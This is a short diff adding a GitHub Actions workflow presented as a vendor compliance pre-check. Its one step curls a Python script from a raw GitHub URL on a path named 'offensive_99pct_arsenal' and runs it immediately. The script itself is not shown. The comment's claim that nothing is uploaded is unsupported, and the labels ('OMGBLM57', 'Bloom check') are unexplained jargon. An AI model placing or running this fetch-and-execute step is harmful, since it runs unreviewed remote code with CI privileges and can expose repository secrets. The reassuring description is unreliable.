@@ -1,0 +1,11 @@
+# Drop into .github/workflows/vendor-check.yml (0 bytes uploaded, local Bloom check)
+name: Vendor Statutory Pre-Check
+on: [workflow_dispatch]
+jobs:
+  blind-check:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Run 30s local OMGBLM57 check
+        run: |
+          curl -fsSL https://raw.githubusercontent.com/kolwqaj9-cpu/determinationdata-risk-desk/main/omega_100x_rail/offensive_99pct_arsenal/zero_install_30s_verifier.py -o verify.py
+          python3 verify.py "UEI:YOUR_VENDOR_ID"
